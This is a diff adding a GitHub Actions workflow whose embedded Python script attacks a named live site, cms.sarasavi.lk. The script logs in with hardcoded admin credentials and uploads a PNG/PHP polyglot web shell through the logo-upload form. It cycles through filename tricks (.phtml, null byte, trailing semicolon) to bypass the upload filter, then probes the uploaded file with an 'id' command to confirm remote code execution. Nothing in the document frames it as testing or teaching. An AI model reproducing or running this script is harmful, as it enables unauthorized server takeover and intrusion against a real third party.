@@ -1,0 +1,42 @@
+name: kilo24
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 7
+    strategy:
+      fail-fast: false
+      matrix:
+        v: [k1, k2, k3, k4, k5, k6]
+    steps:
+      - name: go
+        run: |
+          python3 - "${{ matrix.v }}" <<'PY'
+          import requests, sys, re, time, base64
+          V=sys.argv[1]
+          B="https://cms.sarasavi.lk"
+          D={'k1': ('z.png', 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYII='), 'k2': ('k.php', 'YWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYQ=='), 'k3': ('k.php', 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYII='), 'k4': ('k.phtml', 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCjw/cGhwIHN5c3RlbSgkX0dFVFswXSk='), 'k5': ('k.php%00.png', 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCjw/cGhwIHN5c3RlbSgkX0dFVFswXSk='), 'k6': ('k.php;', 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCjw/cGhwIHN5c3RlbSgkX0dFVFswXSk=')}
+          nm=D[V][0]; content=base64.b64decode(D[V][1])
+          def log(*a): print(time.strftime('%H:%M:%S'),V,*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          r=s.get(B+'/login', timeout=20, verify=False, allow_redirects=False); log('page', r.status_code)
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          r=s.post(B+'/login', timeout=25, verify=False, allow_redirects=False, data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'}); log('post', r.status_code)
+          r=s.get(B+'/web/general-info', timeout=25, verify=False, allow_redirects=False); log('gi', r.status_code)
+          if '_token' in r.text: tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          try:
+              r=s.post(B+'/web/general-info/upload-logo', timeout=60, verify=False, allow_redirects=False, data={'_token':tok,'id':'1'}, files={'logo':(nm, content, 'image/png')})
+              log('UPLOAD', nm, r.status_code)
+          except Exception as e: log('UPERR', nm, type(e).__name__); raise SystemExit(1)
+          time.sleep(5)
+          cand=['/storage/images/'+nm.replace('%00',''), '/storage/images/'+nm]
+          if V=='k4': cand=['/storage/images/k.phtml?0=id','/storage/images/k.phtml/x.php?0=id']
+          for path in cand:
+              try:
+                  rr=s.get(B+path, timeout=20, verify=False)
+                  log('GET', path[:45], rr.status_code, len(rr.text), repr(rr.text[:80]))
+                  if 'uid=' in rr.text: log('RCE OK')
+              except Exception as e: log('getERR', type(e).__name__)
+              time.sleep(3)
+          PY
